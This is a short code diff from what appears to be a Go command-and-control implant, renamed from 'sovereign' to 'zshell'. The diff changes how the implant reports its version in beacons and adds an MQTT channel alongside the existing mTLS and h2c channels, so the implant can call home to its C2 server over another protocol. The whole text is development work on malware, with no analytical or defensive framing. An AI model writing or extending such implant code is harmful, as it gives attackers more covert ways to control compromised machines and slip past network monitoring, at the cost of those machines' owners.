@@ -10,7 +10,7 @@ import (
 	"sync/atomic"
 	"time"
 
-	"github.com/r0si/sovereign/pkg/protocol"
+	"github.com/r0si/zshell/pkg/protocol"
 )
 
 // requeuePendingBeacon puts results/acks that did not reach the server back in
@@ -146,7 +146,7 @@ func doBeacon() {
 	req := BeaconRequest{
 		UUID:            agentUUID,
 		ProtocolVersion: CurrentProtocolVersion,
-		AgentVersion:    AgentVersion,
+		AgentVersion:    effectiveAgentVersion(),
 		Info:            info,
 		// Advertise that this implant can inflate gzip plaintexts. The peer
 		// only compresses after seeing this, so old servers keep sending plain.
@@ -300,6 +300,8 @@ func doBeacon() {
 			respBody = sendMTLSBeacon(sendBody)
 		case curBT == "h2c" || strings.HasPrefix(c2URLAtIndex(int(currentC2Idx.Load())), "h2c://"):
 			respBody = sendH2CBeacon(sendBody)
+		case curBT == "mqtt" || curProto == "mqtt" || strings.HasPrefix(c2URLAtIndex(int(currentC2Idx.Load())), "mqtt://"):
+			respBody = sendMQTTBeacon(sendBody)
 		default:
 			respBody = sendWithMode(sendBody)
 		}
